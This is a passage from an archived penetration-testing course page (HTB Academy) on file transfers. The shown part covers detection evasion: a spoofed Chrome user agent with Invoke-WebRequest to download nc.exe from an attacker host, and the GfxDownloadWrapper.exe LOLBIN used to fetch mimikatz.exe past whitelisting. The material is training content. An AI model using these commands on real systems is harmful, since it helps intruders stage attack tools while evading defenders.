+</code></pre></div><p>This section just scratches the surface on detecting malicious file transfers. It would be an excellent start for any organization to create a whitelist of allowed binaries or a blacklist of binaries known to be used for malicious purposes. Furthermore, hunting for anomalous user agent strings can be an excellent way to catch an attack in progress. We will cover threat hunting and detection techniques in-depth in later modules.</p>
+</div></section>
+<section class="lesson" id="section-9" data-section="9"><div class="lesson-kicker">Bagian 09</div><h1>Evading Detection<a class="anchor" href="#section-9" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<h2 id="section-9-h2-1" class="anchored">Changing User Agent</h2>
+<p>If diligent administrators or defenders have blacklisted any of these User Agents, <a href="https://docs.microsoft.com/en-us/powershell/module/microsoft.powershell.utility/invoke-webrequest?view=powershell-7.1" target="_blank" rel="noopener noreferrer">Invoke-WebRequest</a> contains a UserAgent parameter, which allows for changing the default user agent to one emulating Internet Explorer, Firefox, Chrome, Opera, or Safari. For example, if Chrome is used internally, setting this User Agent may make the request seem legitimate.</p>
+<h4>Listing out User Agents</h4>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\htb&gt;[<span class="hljs-type">Microsoft.PowerShell.Commands.PSUserAgent</span>].GetProperties() | <span class="hljs-built_in">Select-Object</span> Name,<span class="hljs-selector-tag">@</span>{label=<span class="hljs-string">"User Agent"</span>;Expression={[<span class="hljs-type">Microsoft.PowerShell.Commands.PSUserAgent</span>]::<span class="hljs-variable">$</span>(<span class="hljs-variable">$_</span>.Name)}} | <span class="hljs-built_in">fl</span>
+
+Name       : InternetExplorer
+User Agent : Mozilla/<span class="hljs-number">5.0</span> (compatible; MSIE <span class="hljs-number">9.0</span>; Windows NT; Windows NT <span class="hljs-number">10.0</span>; en<span class="hljs-literal">-US</span>)
+
+Name       : FireFox
+User Agent : Mozilla/<span class="hljs-number">5.0</span> (Windows NT; Windows NT <span class="hljs-number">10.0</span>; en<span class="hljs-literal">-US</span>) Gecko/<span class="hljs-number">20100401</span> Firefox/<span class="hljs-number">4.0</span>
+
+Name       : Chrome
+User Agent : Mozilla/<span class="hljs-number">5.0</span> (Windows NT; Windows NT <span class="hljs-number">10.0</span>; en<span class="hljs-literal">-US</span>) AppleWebKit/<span class="hljs-number">534.6</span> (KHTML, like Gecko) Chrome/<span class="hljs-number">7.0</span>.<span class="hljs-number">500.0</span>
+             Safari/<span class="hljs-number">534.6</span>
+
+Name       : Opera
+User Agent : Opera/<span class="hljs-number">9.70</span> (Windows NT; Windows NT <span class="hljs-number">10.0</span>; en<span class="hljs-literal">-US</span>) Presto/<span class="hljs-number">2.2</span>.<span class="hljs-number">1</span>
+
+Name       : Safari
+User Agent : Mozilla/<span class="hljs-number">5.0</span> (Windows NT; Windows NT <span class="hljs-number">10.0</span>; en<span class="hljs-literal">-US</span>) AppleWebKit/<span class="hljs-number">533.16</span> (KHTML, like Gecko) Version/<span class="hljs-number">5.0</span>
+             Safari/<span class="hljs-number">533.16</span>
+</code></pre></div><p>Invoking Invoke-WebRequest to download nc.exe using a Chrome User Agent:</p>
+<h4>Request with Chrome User Agent</h4>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-variable">$UserAgent</span> = [<span class="hljs-type">Microsoft.PowerShell.Commands.PSUserAgent</span>]::Chrome
+<span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-built_in">Invoke-WebRequest</span> http://<span class="hljs-number">10.10</span>.<span class="hljs-number">10.32</span>/nc.exe <span class="hljs-literal">-UserAgent</span> <span class="hljs-variable">$UserAgent</span> <span class="hljs-literal">-OutFile</span> <span class="hljs-string">"C:\Users\Public\nc.exe"</span>
+</code></pre></div><div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">nc -lvnp 80
+
+listening on [any] 80 ...
+connect to [10.10.10.32] from (UNKNOWN) [10.10.10.132] 51313
+GET /nc.exe HTTP/1.1
+User-Agent: Mozilla/5.0 (Windows NT; Windows NT 10.0; en-US) AppleWebKit/534.6
+(KHTML, Like Gecko) Chrome/7.0.500.0 Safari/534.6
+Host: 10.10.10.32
+Connection: Keep-Alive
+</code></pre></div><hr>
+<h2 id="section-9-h2-2" class="anchored">LOLBAS / GTFOBins</h2>
+<p>Application whitelisting may prevent you from using PowerShell or Netcat, and command-line logging may alert defenders to your presence. In this case, an option may be to use a "LOLBIN" (living off the land binary), alternatively also known as "misplaced trust binaries". An example LOLBIN is the Intel Graphics Driver for Windows 10 (GfxDownloadWrapper.exe), installed on some systems and contains functionality to download configuration files periodically. This download functionality can be invoked as follows:</p>
+<h4>Transferring File with GfxDownloadWrapper.exe</h4>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\htb&gt; GfxDownloadWrapper.exe <span class="hljs-string">"http://10.10.10.132/mimikatz.exe"</span> <span class="hljs-string">"C:\Temp\nc.exe"</span>
+</code></pre></div><p>Such a binary might be permitted to run by application whitelisting and be excluded from alerting. Other, more commonly available binaries are also available, and it is worth checking the <a href="https://lolbas-project.github.io/" target="_blank" rel="noopener noreferrer">LOLBAS</a> project to find a suitable "file download" binary that exists in your environment. Linux's equivalent is the <a href="https://gtfobins.github.io/" target="_blank" rel="noopener noreferrer">GTFOBins</a> project and is definitely also worth checking out. As of the time of writing, the GTFOBins project provides useful information on nearly 40 commonly installed binaries that can be used to perform file transfers.</p>
+<hr>
+<h2 id="section-9-h2-3" class="anchored">Closing Thoughts</h2>
+<p>As we've seen in this module, there are many ways to transfer files to and from our attack host between Windows and Linux systems. It's worth practicing as many of these as possible throughout the modules in the Penetration Tester path. Got a web shell on a target? Try downloading a file to the target for additional enumeration using Certutil. Need to download a file off the target? Try an Impacket SMB server or a Python web server with upload capabilities. Refer back to this module periodically and strive to use all the methods taught in some fashion. Also, take some time whenever you're working on a target or lab to search for a LOLBin or GTFOBin that you've never worked with before to accomplish your file transfer goals.</p>
+</div></section>
+  </article>
+  <aside class="toc" aria-label="Daftar isi modul">
+    <div class="toc-head"><span>Daftar isi</span><span class="toc-count">9 bagian</span></div>
+      <div class="toc-filter"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg><input type="search" id="toc-filter" placeholder="Cari bagian…" aria-label="Cari bagian"></div>
+      <ol class="toc-list" id="toc-list"><li><a href="#section-1" data-toc-link="section-1"><span class="toc-num">01</span><span>File Transfers</span></a></li><li><a href="#section-2" data-toc-link="section-2"><span class="toc-num">02</span><span>Windows File Transfer Methods</span></a><ol class="toc-sub"><li><a href="#section-2-h2-1" data-toc-link="section-2-h2-1">Introduction</a></li><li><a href="#section-2-h2-2" data-toc-link="section-2-h2-2">Download Operations</a></li><li><a href="#section-2-h2-3" data-toc-link="section-2-h2-3">PowerShell Base64 Encode &amp; Decode</a></li><li><a href="#section-2-h2-4" data-toc-link="section-2-h2-4">PowerShell Web Downloads</a></li><li><a href="#section-2-h2-5" data-toc-link="section-2-h2-5">SMB Downloads</a></li><li><a href="#section-2-h2-6" data-toc-link="section-2-h2-6">FTP Downloads</a></li><li><a href="#section-2-h2-7" data-toc-link="section-2-h2-7">Upload Operations</a></li><li><a href="#section-2-h2-8" data-toc-link="section-2-h2-8">PowerShell Base64 Encode &amp; Decode</a></li></ol></li><li><a href="#section-3" data-toc-link="section-3"><span class="toc-num">03</span><span>Transferring Files with Code</span></a><ol class="toc-sub"><li><a href="#section-3-h2-1" data-toc-link="section-3-h2-1">Python</a></li><li><a href="#section-3-h2-2" data-toc-link="section-3-h2-2">PHP</a></li><li><a href="#section-3-h2-3" data-toc-link="section-3-h2-3">Other Languages</a></li><li><a href="#section-3-h2-4" data-toc-link="section-3-h2-4">JavaScript</a></li><li><a href="#section-3-h2-5" data-toc-link="section-3-h2-5">VBScript</a></li><li><a href="#section-3-h2-6" data-toc-link="section-3-h2-6">Upload Operations using Python3</a></li><li><a href="#section-3-h2-7" data-toc-link="section-3-h2-7">Section Recap</a></li></ol></li><li><a href="#section-4" data-toc-link="section-4"><span class="toc-num">04</span><span>Miscellaneous File Transfer Methods</span></a><ol class="toc-sub"><li><a href="#section-4-h2-1" data-toc-link="section-4-h2-1">Netcat</a></li><li><a href="#section-4-h2-2" data-toc-link="section-4-h2-2">File Transfer with Netcat and Ncat</a></li><li><a href="#section-4-h2-3" data-toc-link="section-4-h2-3">PowerShell Session File Transfer</a></li><li><a href="#section-4-h2-4" data-toc-link="section-4-h2-4">RDP</a></li><li><a href="#section-4-h2-5" data-toc-link="section-4-h2-5">Practice Makes Perfect</a></li></ol></li><li><a href="#section-5" data-toc-link="section-5"><span class="toc-num">05</span><span>Protected File Transfers</span></a><ol class="toc-sub"><li><a href="#section-5-h2-1" data-toc-link="section-5-h2-1">File Encryption on Windows</a></li><li><a href="#section-5-h2-2" data-toc-link="section-5-h2-2">File Encryption on Linux</a></li></ol></li><li><a href="#section-6" data-toc-link="section-6"><span class="toc-num">06</span><span>Catching Files over HTTP/S</span></a><ol class="toc-sub"><li><a href="#section-6-h2-1" data-toc-link="section-6-h2-1">HTTP/S</a></li><li><a href="#section-6-h2-2" data-toc-link="section-6-h2-2">Nginx - Enabling PUT</a></li><li><a href="#section-6-h2-3" data-toc-link="section-6-h2-3">Using Built-in Tools</a></li></ol></li><li><a href="#section-7" data-toc-link="section-7"><span class="toc-num">07</span><span>Living off The Land</span></a><ol class="toc-sub"><li><a href="#section-7-h2-1" data-toc-link="section-7-h2-1">Using the LOLBAS and GTFOBins Project</a></li><li><a href="#section-7-h2-2" data-toc-link="section-7-h2-2">Other Common Living off the Land tools</a></li><li><a href="#section-7-h2-3" data-toc-link="section-7-h2-3">Extra Practice</a></li></ol></li><li><a href="#section-8" data-toc-link="section-8"><span class="toc-num">08</span><span>Detection</span></a></li><li><a href="#section-9" data-toc-link="section-9"><span class="toc-num">09</span><span>Evading Detection</span></a><ol class="toc-sub"><li><a href="#section-9-h2-1" data-toc-link="section-9-h2-1">Changing User Agent</a></li><li><a href="#section-9-h2-2" data-toc-link="section-9-h2-2">LOLBAS / GTFOBins</a></li><li><a href="#section-9-h2-3" data-toc-link="section-9-h2-3">Closing Thoughts</a></li></ol></li></ol>
+    <div class="toc-foot"><span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="9"/><path d="M12 11v5"/><path d="M12 8h.01"/></svg> Daftar isi mengikuti posisi baca Anda.</span></div>
+  </aside>
+</div>
+
+<nav class="module-nav" aria-label="Navigasi modul">
+  <a class="module-nav-link prev" href="../file-inclusion/"><span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M19 12H5"/><path d="m11 18-6-6 6-6"/></svg> Sebelumnya</span><strong>File Inclusion</strong></a>
+  <a class="module-nav-link next" href="../file-upload-attacks/"><span>Berikutnya <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M5 12h14"/><path d="m13 6 6 6-6 6"/></svg></span><strong>File Upload Attacks</strong></a>
+</nav>
+    </main>
+    <footer class="site-footer">
+      <span>HTB Academy Library · arsip pembelajaran cybersecurity</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg> Bookmark disimpan di browser ini</span>
+    </footer>
+  </div>
+</div>
+
+<div class="search-modal" id="search-modal" hidden>
+  <div class="search-backdrop" data-search-close></div>
+  <div class="search-panel" role="dialog" aria-modal="true" aria-labelledby="search-title">
+    <div class="search-head">
+      <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg>
+      <input id="search-input" type="search" placeholder="Cari modul, topik, atau isi materi…" autocomplete="off" spellcheck="false" aria-label="Cari modul, topik, atau isi materi">
+      <button class="icon-btn" type="button" data-search-close aria-label="Tutup pencarian"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 6l12 12"/><path d="M18 6 6 18"/></svg></button>
+    </div>
+    <div class="search-body" id="search-results">
+      <div class="search-hint"><span>Ketik minimal 2 karakter.</span><span><kbd>↑</kbd><kbd>↓</kbd> navigasi <kbd>Enter</kbd> buka</span></div>
+    </div>
+    <div class="search-foot">Pencarian mencakup seluruh modul dan judul bagian materi.</div>
+  </div>
+</div>
+
+<div class="lightbox" id="lightbox" hidden>
+  <div class="lightbox-backdrop" data-lightbox-close></div>
+  <figure class="lightbox-figure">
+    <button class="icon-btn lightbox-close" type="button" data-lightbox-close aria-label="Tutup gambar"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 6l12 12"/><path d="M18 6 6 18"/></svg></button>
+    <img id="lightbox-img" alt="">
+    <figcaption><span id="lightbox-caption"></span><a id="lightbox-download" href="#" download><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3v12"/><path d="m7 10 5 5 5-5"/><path d="M4 21h16"/></svg> Unduh gambar</a></figcaption>
+  </figure>
+</div>
+
+<script src="../../assets/js/catalog.js"></script>
+<script src="../../assets/js/app.js"></script>
+</body>
+</html>
